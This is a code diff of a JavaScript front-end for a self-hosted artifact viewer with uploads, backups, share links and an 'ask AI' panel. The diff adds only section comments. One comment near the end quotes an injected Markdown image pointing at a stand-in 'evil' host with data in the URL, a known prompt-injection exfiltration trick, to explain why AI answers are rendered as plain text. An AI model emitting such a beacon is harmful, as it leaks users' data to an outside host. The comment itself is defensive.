@@ -1,3 +1,4 @@
+// ==== Shared: focus rings, helpers, icons, state ==== (sections run top to bottom in this order: keep it)
 addEventListener("pointerdown", () => document.documentElement.classList.add("ptr"), true);
 addEventListener("keydown", e => { if (e.key === "Tab") document.documentElement.classList.remove("ptr"); }, true);
 // A button that gets focus while using touch or a mouse (a tap, dialog.show() picking its first button, focus coming back on close)
@@ -61,6 +62,7 @@ let cur = null;
 let aiSt = null, aiFor = "", aiHist = [], aiCtl = null;
 let gone = ""; // an artifact found deleted elsewhere (fetchOne): not asked for again
 
+// ==== List: projects, search, tags, rows ====
 // all: every artifact; items: all narrowed by the search text and picked tags (client-side, one fetch).
 let loadSeq = 0, all = [], sugs = [];
 const picked = new Set();
@@ -202,6 +204,7 @@ function render() {
   $("#items").replaceChildren(...rows);
 }
 
+// ==== Viewer: the artifact shown, photos ====
 // URL hash: #<id> (latest, follows new versions) or #<id>/v<N>.
 function parseHash() {
   const [id, v] = location.hash.slice(1).split("/");
@@ -355,6 +358,7 @@ $("#full").addEventListener("click", e => {
   const i = [...g.children].findIndex(x => { const r = x.getBoundingClientRect(); return (r.top + r.bottom) / 2 > top; });
   viewPhotos(Math.max(i, 0));
 });
+// ==== Keys, sidebar, refresh ====
 addEventListener("keydown", e => { if (e.key === "Escape" && picked.size && !$("#q").value && !$("dialog[open]:modal")) clearTags(); });
 $("#q").addEventListener("input", apply);
 // Enter takes the top tag suggestion.
@@ -394,6 +398,7 @@ async function fetchOne(id) {
   cur = (await r.json()).artifact;
   show();
 }
+// ==== Versions and deleting ====
 $("#ver").addEventListener("change", e => {
   const a = cur;
   if (!a) return;
@@ -434,6 +439,7 @@ $("#rm-go").addEventListener("click", async () => {
 $("#rm-no").addEventListener("click", () => $("#rm").close());
 $("#rm").addEventListener("close", () => { rmTarget = null; });
 
+// ==== Upload: new artifacts and versions (ask() here is the upload dialog, not AI に聞く) ====
 // Manual upload: "+" (on iPhone: files, photos) or a drop anywhere (Mac; folders too). The server checks names and paths.
 // The target of a new version is fixed when the dialog opens (keys can't change it meanwhile).
 let upFiles = [], upTarget = null, xhr = null;
@@ -574,6 +580,7 @@ $("#up").addEventListener("close", () => { xhr?.abort(); xhr = null; upFiles = [
 // "+": a file, or text copied from Claude or ChatGPT (an HTML page, an SVG, notes), pasted. No file app in between.
 $("#add").addEventListener("click", () => $("#addm").showModal());
 $("#addm-no").addEventListener("click", () => $("#addm").close());
+// ==== Settings: backup and restore ====
 // Settings: for now, backup. The zip holds every artifact and version (not the tailnet keys).
 let importing = false; // reopening the dialog meanwhile keeps the message and can't start a second one
 const impSay = (text, ok) => { $("#set-msg").textContent = text; $("#set-msg").className = ok ? "files" : "err"; };
@@ -602,6 +609,7 @@ $("#imp").addEventListener("change", async () => {
     load(); // what went in before a failure shows too
   }
 });
+// ==== Share links, sending and saving ====
 // Share links: one version, for people without Tailscale (served through Funnel). Made and revoked only here.
 let shareFor = null, shareTimer = 0; // the artifact and version the share dialog is for
 const shareRow = (o, withTitle) => {
@@ -774,6 +782,7 @@ $("#sh-make").addEventListener("click", async () => {
 });
 $("#sh-set").addEventListener("click", () => { $("#sh").close(); $("#gear").click(); });
 $("#sh-no").addEventListener("click", () => $("#sh").close());
+// ==== Add: paste text, pick or drop files ====
 $("#addm-file").addEventListener("click", () => { $("#addm").close(); $("#pick").click(); });
 $("#addm-paste").addEventListener("click", () => {
   $("#addm").close();
@@ -819,6 +828,7 @@ addEventListener("drop", async e => {
   ask(list, title);
 });
 
+// ==== Edit ====
 // Edit title, tags and description: no new version. The artifact is fixed when the dialog opens.
 let edId = null;
 $("#edit").addEventListener("click", () => {
@@ -850,6 +860,7 @@ $("#ed-go").addEventListener("click", save);
 $("#ed-no").addEventListener("click", () => $("#ed").close());
 for (const i of ["#ed-title", "#ed-proj"]) $(i).addEventListener("keydown", e => { if (enter(e)) { e.preventDefault(); save(); } });
 $("#ed").addEventListener("close", () => { edId = null; });
+// ==== AI に聞く ====
 // AI に聞く: the owner's Claude Code on the Mac answers about the version shown, streamed as NDJSON.
 // The answer is put in as text only: no Markdown, links or images, so it can't load anything (an injected
 // "![](https://evil/?data)" stays text).
@@ -949,5 +960,6 @@ async function aiAsk() {
 }
 $("#ai-go").addEventListener("click", aiAsk);
 $("#ai-q").addEventListener("keydown", e => { if (enter(e) && !e.shiftKey) { e.preventDefault(); if (!aiCtl) aiAsk(); } }); // Enter never stops it
+// ==== Start ====
 load();
 aiStatus();
